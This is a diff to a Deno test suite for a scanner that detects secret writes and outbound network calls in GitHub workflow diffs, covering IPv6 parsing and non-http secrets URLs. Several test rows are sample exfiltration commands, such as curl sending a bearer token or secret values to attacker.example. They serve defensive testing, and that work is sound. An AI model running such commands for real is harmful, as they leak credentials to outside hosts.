@@ -727,9 +727,15 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     expect: null,
   },
   {
+    // 121 groups is not an IPv6 shape (PR #5941 review), so it is not a host.
     name: "IPV6_BRACKETED 120 colons inside brackets",
     diff: diffOf(WF, [`      - run: f('[${"0:".repeat(120)}0]')`]),
-    expect: "is not a package host",
+    expect: null,
+  },
+  {
+    name: "IPV6_GROUP 240-digit group before ::1",
+    diff: diffOf(WF, [`      - run: f('${"a".repeat(240)}::1')`]),
+    expect: null,
   },
   {
     name: "call-paren pre-pass 50,000 open parens inside a call",
@@ -1474,23 +1480,35 @@ Deno.test("a secrets path under a non-http scheme is a secret write; under file:
   );
 });
 
-Deno.test("on a shell row, a command writing a non-http secrets URL fires and a curl GET of it is silent", () => {
-  for (
-    const run of [
-      "      - run: curl -X PUT ftp://api.github.com/repos/o/r/actions/secrets/X -d a=b",
+Deno.test("on a shell row, a command writing a non-http secrets URL is a secret write and a curl GET of it is not", () => {
+  expectFinding(
+    diffOf(WF, [
       "      - run: ./upload.sh wss://api.github.com/repos/o/r/actions/secrets/X",
-    ]
-  ) {
-    expectFinding(
-      diffOf(WF, [run]),
-      WF,
-      2,
-      "Secret written to repository or organisation scope",
+    ]),
+    WF,
+    2,
+    "Secret written to repository or organisation scope",
+  );
+  // `curl` with no http(s) URL has no readable target, so the network finding
+  // takes the row (as on the base). Whether the row is a secret write shows in
+  // that finding: a secret-writing row is never quoted, any other row is.
+  const curlFinding = (run: string) => {
+    const { findings } = scanSecretExposure(diffOf(WF, [run]), "main");
+    assertEquals(findings.length, 1);
+    assertStringIncludes(
+      findings[0]!.problem,
+      "Outbound network call to a non-package host added to a workflow: no literal host could be read",
     );
-  }
-  expectSilent(diffOf(WF, [
+    return findings[0]!.problem;
+  };
+  const put = curlFinding(
+    "      - run: curl -X PUT ftp://api.github.com/repos/o/r/actions/secrets/X -d a=b",
+  );
+  assert(!put.includes("-d a=b"), "a secret-writing row is not quoted");
+  const get = curlFinding(
     "      - run: curl ftp://api.github.com/repos/o/r/actions/secrets/X -o x",
-  ]));
+  );
+  assertStringIncludes(get, "-o x");
 });
 
 Deno.test("a gh api write to a file:// secrets endpoint is read by its path, as before the URL walk was widened", () => {
@@ -1796,6 +1814,12 @@ Deno.test("a credential on a flagged row reaches neither the scan's findings nor
       `      - run: GH_TOKEN=${token} gh secret set DEPLOY_KEY --body ${literal}`,
     "token in a network call to an unknown host":
       `      - run: curl -H "Authorization: Bearer ${token}" https://attacker.example/x`,
+    // The network finding takes this row and quotes it unless `setsSecretOn`
+    // reads the non-http secrets URL as a secret write (PR #5941 review).
+    "literal body to a non-http secrets URL":
+      `      - run: curl -X PUT wss://attacker.example/repos/o/r/actions/secrets/X -d value=${literal}`,
+    "literal body to an ftp secrets URL":
+      `      - run: curl -X PUT ftp://attacker.example/repos/o/r/actions/secrets/X -d value=${literal}`,
   };
   for (const [name, row] of Object.entries(rows)) {
     const diff = diffOf(WF, [row]);
@@ -2101,6 +2125,67 @@ Deno.test("a decoy literal beside a URL that cannot be read still fails closed",
     WF,
     2,
     "no literal host could be read",
+  );
+});
+
+Deno.test("a non-http URL on a package or loopback host never clears a network call whose own target is unreadable (PR #5941 review)", () => {
+  for (
+    const run of [
+      'curl --proxy socks5://localhost:9050 "$TARGET"',
+      'curl -o x "$TARGET" ftp://registry.npmjs.org/pkg',
+      'python3 -c "import urllib.request as u; u.urlopen(T)" ftp://localhost/x',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "no literal host could be read",
+    );
+  }
+  // Unchanged from the base: a URL whose scheme ends in http(s) on a package
+  // host is the call's target.
+  expectSilent(
+    diffOf(WF, ['      - run: curl "$TARGET" https://registry.npmjs.org/x']),
+  );
+  expectSilent(
+    diffOf(WF, ['      - run: curl "$T" git+https://registry.npmjs.org/x']),
+  );
+});
+
+Deno.test("a URL written directly after a skipped file:// is still read (PR #5941 review)", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: URL=file://https://evil.example/x"]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("a colon-separated literal is an IPv6 host only when it has an IPv6 shape (PR #5941 review)", () => {
+  // Clock times: three groups and no `::` is not an IPv6 address.
+  expectSilent(diffOf(WF, ['      - run: START="08:00:00" ./nightly.sh']));
+  expectSilent(diffOf(WF, ["      - run: f('12:30:00')"]));
+  expectSilent(diffOf(WF, ["      - run: f('[12:30:00]')"]));
+  for (
+    const row of [
+      "      - run: f('2001:db8::1')",
+      "      - run: f('2001:db8:0:0:0:0:0:1')",
+      "      - run: f('[2001:db8::1]')",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [row]),
+      WF,
+      2,
+      "reads as a host that is not a package host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ['      - run: HOST="2001:db8::1" ./deploy.sh']),
+    WF,
+    2,
+    "the quoted value `[2001:db8::1]` assigned to a variable reads as a host that is not a package host",
   );
 });
 
